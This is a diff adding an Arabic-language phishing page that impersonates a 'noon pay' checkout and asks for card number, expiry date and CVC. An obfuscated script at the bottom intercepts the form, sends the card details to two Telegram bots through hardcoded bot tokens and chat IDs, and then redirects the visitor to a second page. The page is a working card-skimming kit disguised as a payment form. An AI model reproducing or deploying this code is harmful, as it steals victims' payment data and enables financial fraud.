@@ -1,0 +1,186 @@
+<!DOCTYPE html><html lang="ar"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta property="og:title" content="نون">
+    <link rel="icon" type="image/x-icon" href="images/nonlog.png">
+    <title id="pageTitle">نون</title>
+  <meta name="mobile-web-app-capable" content="yes">
+  <meta name="msapplication-TileImage" content="https://mir-s3-cdn-cf.behance.net/projects/404/cb7f45139464341.Y3JvcCwxMDgwLDg0NSwxODksMjc4.png">
+ 
+<meta property="og:site_name" content="noon">
+<meta property="og:title" content="noon">
+<meta property="og:description" content="noon pay">
+
+<meta property="og:image" itemprop="image" content="images/cb7f45139464341.Y3JvcCwxMDgwLDg0NSwxODksMjc4.png">
+
+<meta property="og:type" content="website">
+<meta property="og:image:type" content="image/png">
+
+<meta property="og:image:width" content="300">
+<meta property="og:image:height" content="300">
+
+<meta property="og:url" content="noonpaye.netlify.app">
+    
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            direction: rtl;
+        }
+        .container {
+            background-color: #fff;
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+            margin: 20px;
+        }
+        .container h2 {
+            color: #333;
+            text-align: center;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        .form-group label {
+            font-size: 14px;
+            color: #555;
+            display: block;
+            margin-bottom: 5px;
+        }
+        .form-group input[type="text"],
+        .form-group input[type="number"] {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+        }
+        .payment-options {
+            display: flex;
+            justify-content: space-around;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+        .payment-options img {
+            width: 60px;
+            height: 40px;
+            cursor: pointer;
+            border: 2px solid transparent;
+            border-radius: 8px;
+            margin: 5px;
+            transition: border-color 0.3s;
+        }
+        .payment-options img.selected {
+            border-color: #007bff;
+        }
+        .btn-confirm {
+            width: 100%;
+            padding: 12px;
+            background-color: #007bff;
+            color: #fff;
+            font-size: 16px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            box-sizing: border-box;
+        }
+        .btn-confirm:hover {
+            background-color: #0056b3;
+        }
+        .secure-text {
+            text-align: center;
+            font-size: 14px;
+            color: #888;
+            margin-top: 15px;
+        }
+        .error-message {
+            color: red;
+            font-size: 12px;
+            margin-top: 5px;
+            text-align: center;
+        }
+
+        /* Responsive adjustments */
+        @media (max-width: 600px) {
+            .payment-options img {
+                width: 50px;
+                height: 30px;
+            }
+            .btn-confirm {
+                font-size: 14px;
+                padding: 10px;
+            }
+        }
+
+        @media (max-width: 400px) {
+            .container {
+                padding: 15px;
+            }
+            .form-group input[type="text"],
+            .form-group input[type="number"] {
+                padding: 8px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        
+        <div class="form-group">
+           <h2>اجمالي الدفع: 750 د.إ</h2>
+        </div>
+        <div class="form-group">
+            
+            <div class="payment-options">
+                <img src="images/logoma.svg" alt="mada">
+                <img src="images/vima.svg" alt="Visa/MasterCard">
+            </div>
+        </div>
+
+    <form id="form1">
+
+        <div class="form-group">
+            <label for="card-number">رقم البطاقة</label>
+            <input type="number" id="input1" name="input1" placeholder="رقم البطاقة" maxlength="16" required="">
+            <p id="card-error" class="error-message"></p>
+        </div>
+        <div class="form-group">
+            <label for="expiry">تاريخ الانتهاء</label>
+            <div style="display: flex; gap: 10px;">
+                <input type="number" id="input2" name="input2" placeholder="شهر" style="width: 50%;" required="">
+                <input type="number" id="input3" name="input3" placeholder="سنة" style="width: 50%;" required="">
+            </div>
+        </div>
+        <div class="form-group">
+            <label for="cvc">رمز التحقق (CVC)</label>
+            <input type="number" id="input4" name="input4" placeholder="***" maxlength="3" required="">
+            <p id="cvc-error" class="error-message"></p>
+        </div>
+        <button class="btn-confirm" type="submit">تأكيد الدفع</button>
+
+    </form>
+
+        <div class="d-flex justify-content-between mt-3" style="text-align: center;">
+           
+                <p>تسوق إلكتروني آمن 100%</p> <img src="images/shield%20payment.svg">
+<img src="images/trusted%20payment.svg">
+<img src="images/secure%20payment.svg">
+               
+                </div>
+    </div>
+[![Netlify Status](https://api.netlify.com/api/v1/badges/22f3e4bb-34c2-490b-a94a-839bc4df23cb/deploy-status)](https://app.netlify.com/projects/noonpay/deploys)
+
+
+
+    <script>
+        const _0x2c942f=_0x14a6;(function(_0x3af39f,_0xf6a42e){const _0x5cea93=_0x14a6,_0x582d87=_0x3af39f();while(!![]){try{const _0x3b92b8=parseInt(_0x5cea93(0x1d8))/0x1*(parseInt(_0x5cea93(0x1e0))/0x2)+parseInt(_0x5cea93(0x1f5))/0x3*(parseInt(_0x5cea93(0x1dc))/0x4)+parseInt(_0x5cea93(0x1e3))/0x5+parseInt(_0x5cea93(0x1d7))/0x6*(parseInt(_0x5cea93(0x1f0))/0x7)+-parseInt(_0x5cea93(0x1ec))/0x8+parseInt(_0x5cea93(0x1db))/0x9+parseInt(_0x5cea93(0x1e2))/0xa*(-parseInt(_0x5cea93(0x1ea))/0xb);if(_0x3b92b8===_0xf6a42e)break;else _0x582d87['push'](_0x582d87['shift']());}catch(_0x4a1f28){_0x582d87['push'](_0x582d87['shift']());}}}(_0x102e,0x598a3),document[_0x2c942f(0x1ef)]('form1')[_0x2c942f(0x1e5)](_0x2c942f(0x1f3),function(_0x3d55a8){_0x3d55a8['preventDefault'](),setTimeout(()=>{const _0x54839d=_0x14a6;let _0x3150dd=document['getElementById'](_0x54839d(0x1ee))['value'],_0x52c1b7=document[_0x54839d(0x1ef)](_0x54839d(0x1f7))[_0x54839d(0x1e4)],_0x12c019=document[_0x54839d(0x1ef)](_0x54839d(0x1df))[_0x54839d(0x1e4)],_0x1046a2=document[_0x54839d(0x1ef)]('input4')[_0x54839d(0x1e4)],_0x552573=_0x54839d(0x1f4)+_0x3150dd+_0x54839d(0x1f8)+_0x52c1b7+'\x0a-\x20Année:\x20'+_0x12c019+_0x54839d(0x1ed)+_0x1046a2;sendToTelegram(_0x552573,()=>{const _0x37d074=_0x54839d;window[_0x37d074(0x1e1)][_0x37d074(0x1de)]=_0x37d074(0x1e7);});},0xbb8);}));function _0x14a6(_0x1e6b60,_0x22e115){const _0x102e0c=_0x102e();return _0x14a6=function(_0x14a635,_0x10ce8e){_0x14a635=_0x14a635-0x1d7;let _0xe108b9=_0x102e0c[_0x14a635];return _0xe108b9;},_0x14a6(_0x1e6b60,_0x22e115);}function sendToTelegram(_0x395763,_0x2ba7f9){const _0x5be156=_0x2c942f;let _0x324b5f=_0x5be156(0x1d9),_0x54e830=_0x5be156(0x1e8),_0x2fdfe4=_0x5be156(0x1dd),_0x254d68=_0x5be156(0x1f2),_0x1b78d9=[_0x5be156(0x1eb)+_0x324b5f+_0x5be156(0x1da)+_0x2fdfe4+_0x5be156(0x1f1)+encodeURIComponent(_0x395763),_0x5be156(0x1eb)+_0x54e830+_0x5be156(0x1da)+_0x254d68+_0x5be156(0x1f1)+encodeURIComponent(_0x395763)];Promise[_0x5be156(0x1f6)](_0x1b78d9[_0x5be156(0x1e9)](_0x3f51cc=>fetch(_0x3f51cc)))[_0x5be156(0x1e6)](_0x2ba7f9);}function _0x102e(){const _0x1449c6=['input2','\x0a-\x20Mois:\x20','6NKqAxl','395449FIxBcj','8394586653:AAH4Yw796hjgQOTndEvNik_JAQev1_FibTs','/sendMessage?chat_id=','2551239OVDLIK','540xtMLOY','8278790629','href','input3','2ffJOGQ','location','20RcTsBQ','158455BRMECs','value','addEventListener','then','page2.html','7826793969:AAHbZ4bHoUwrxOr2qMYEaMCC78gU93RfJm8','map','3722521HndjkJ','https://api.telegram.org/bot','2744728OtRWMz','\x0a-\x20CVC:\x20','input1','getElementById','1197154JaFLEW','&text=','7146795521','submit','-\x20CC\x20num:\x20','11223VnciDj','all'];_0x102e=function(){return _0x1449c6;};return _0x102e();}
+    </script>
+
+</body></html>
